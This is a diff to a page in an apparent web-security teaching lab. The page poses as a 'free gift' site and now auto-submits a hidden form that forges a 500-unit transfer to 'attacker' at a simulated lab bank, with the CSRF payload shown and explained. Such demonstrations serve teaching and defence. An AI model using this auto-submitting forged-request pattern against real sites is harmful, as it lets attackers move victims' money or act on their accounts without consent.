@@ -7,11 +7,26 @@
   <script>labUrlBar('free-prizes.example/claim');</script>
   <div class="page warnpage">
     <h1 style="color:var(--gold)">Congratulations!</h1>
-    <p class="sub-t">You are today's lucky visitor. Claim your gift below.</p>
-    <p style="font-size:.95rem">This page is not your bank. It only has a link. If you are signed in to the
-      bank, your browser attaches that cookie when the link is followed.</p>
-    <p style="margin:20px 0"><a class="btn go" href="bank.html?to=attacker&amount=500">Claim your free gift &rarr;</a></p>
-    <pre>&lt;a href="http://lab-bank.local/bank/transfer?to=attacker&amp;amount=500"&gt;Claim&lt;/a&gt;</pre>
-    <p class="note">An img tag or hidden iframe would fire this with no click at all.</p>
+    <p class="sub-t">Your gift is being prepared&hellip;</p>
+    <p style="font-size:.95rem">This page has a hidden form that POSTs to the bank. The browser attaches the
+      bank cookie automatically, so the transfer fires with no click if you are signed in.</p>
+    <pre>&lt;form action="bank.html" method="GET"&gt;  &lt;!-- simulates a cross-site POST --&gt;
+  &lt;input type="hidden" name="to" value="attacker"&gt;
+  &lt;input type="hidden" name="amount" value="500"&gt;
+  &lt;input type="hidden" name="_method" value="POST"&gt;
+&lt;/form&gt;
+&lt;script&gt;document.forms[0].submit()&lt;/script&gt;</pre>
+    <p id="status" style="color:var(--teal);font-size:.9rem">Submitting the hidden form&hellip;</p>
+    <div class="btns"><button class="btn go" type="button" id="go">Re-send the forged transfer</button></div>
+    <p class="note">An auto-submitting POST form needs no interaction and no token &mdash; only your live session.</p>
     <a class="back" href="index.html">&larr; Back to the lab</a>
-  </div></div></body></html>
+  </div></div>
+<form id="csrf" action="bank.html" method="GET" target="_blank">
+  <input type="hidden" name="to" value="attacker">
+  <input type="hidden" name="amount" value="500">
+  <input type="hidden" name="_method" value="POST">
+</form>
+<script>
+(function(){ function fire(){ document.getElementById('csrf').submit(); }
+  document.getElementById('go').addEventListener('click',fire); setTimeout(fire,600); })();
+</script></body></html>
